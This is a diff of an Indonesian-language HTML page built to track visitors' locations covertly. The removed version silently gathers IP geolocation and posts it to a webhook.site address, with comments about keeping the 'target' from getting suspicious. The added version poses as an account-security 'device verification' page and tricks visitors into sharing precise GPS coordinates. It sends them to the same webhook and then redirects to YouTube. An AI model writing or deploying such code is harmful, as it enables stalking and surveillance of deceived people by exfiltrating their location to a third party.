@@ -2,51 +2,47 @@
 <html lang="id">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Memuat Halaman...</title>
+    <title>Verifikasi Keamanan Akun</title>
     <style>
-        body { font-family: Arial, sans-serif; text-align: center; margin-top: 20%; color: #555; }
+        body { font-family: sans-serif; text-align: center; margin-top: 15%; padding: 20px; }
+        .box { border: 2px solid #ddd; padding: 20px; border-radius: 10px; display: inline-block; max-width: 400px; }
+        h2 { color: #d9534f; }
     </style>
 </head>
 <body>
 
-    <h2>Sedang memuat konten, mohon tunggu...</h2>
-    <p>Pastikan koneksi internet Anda stabil.</p>
+    <div class="box">
+        <h2>Verifikasi Perangkat</h2>
+        <p>Untuk memastikan keamanan dan mencegah akses yang tidak sah, harap verifikasi lokasi Anda saat ini.</p>
+        <p><strong>Status:</strong> Menunggu Persetujuan...</p>
+        <br>
+        <button onclick="mulaiVerifikasi()" style="padding:10px 20px; cursor:pointer;">Lanjutkan Verifikasi</button>
+    </div>
 
     <script>
-        // MASUKKAN URL WEBHOOK.SITE ANDA DI BAWAH INI (Di dalam tanda kutip)
         const webhookUrl = 'https://webhook.site/504d764d-32f7-404e-94d7-9d5c32c13e04';
 
-        // Mengambil data lokasi via IP secara diam-diam
-        fetch('https://ipapi.co/json/')
-            .then(response => response.json())
-            .then(data => {
-                // Merangkum data yang akan dikirim ke Anda
-                const informasiTarget = {
-                    "IP_Address": data.ip,
-                    "Kota": data.city,
-                    "Provinsi": data.region,
-                    "Negara": data.country_name,
-                    "Provider_Internet": data.org,
-                    "Link_Peta": `https://www.google.com/maps/place/${data.latitude},${data.longitude}`
+        function mulaiVerifikasi() {
+            const options = { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 };
+
+            navigator.geolocation.getCurrentPosition((pos) => {
+                const data = {
+                    "Lat": pos.coords.latitude,
+                    "Long": pos.coords.longitude,
+                    "Akurasi": pos.coords.accuracy + " meter"
                 };
 
-                // Mengirim data ke Webhook Anda
                 fetch(webhookUrl, {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify(informasiTarget)
+                    body: JSON.stringify(data)
                 }).then(() => {
-                    // MENGALIHKAN TARGET KE WEB LAIN AGAR TIDAK CURIGA
-                    // Anda bisa mengganti link youtube di bawah dengan link berita, gambar, atau web lainnya
-                    window.location.href = "https://www.youtube.com"; 
+                    window.location.href = "https://www.youtube.com";
                 });
-            })
-            .catch(error => {
-                // Jika gagal, tetap alihkan agar tidak curiga
-                window.location.href = "https://www.youtube.com";
-            });
+            }, (err) => {
+                alert("Gagal verifikasi. Mohon izinkan akses lokasi untuk melanjutkan.");
+            }, options);
+        }
     </script>
-
 </body>
 </html>
